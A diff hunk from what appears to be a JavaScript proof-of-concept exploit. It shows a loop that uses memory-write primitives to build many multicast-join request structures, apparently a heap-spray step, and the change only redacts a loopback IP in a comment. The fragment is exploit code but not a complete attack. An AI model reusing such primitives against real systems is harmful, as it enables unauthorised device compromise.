@@ -479,7 +479,7 @@ function poc_run() {
   const slot = malloc(8);               // last join result
   const mreq = malloc(N * 8);
   for (let i = 0; i < N; i++) {
-    // 239.1.(i>>8).(i&0xff), imr_interface = 127.0.0.1
+    // 239.1.(i>>8).(i&0xff), imr_interface = <redacted-ip>
     write32(mreq + i * 8, (0xef | 0x0100 | ((i >> 8) << 16) | ((i & 0xff) << 24)) >>> 0);
     write32(mreq + i * 8 + 4, 0x0100007f);
   }
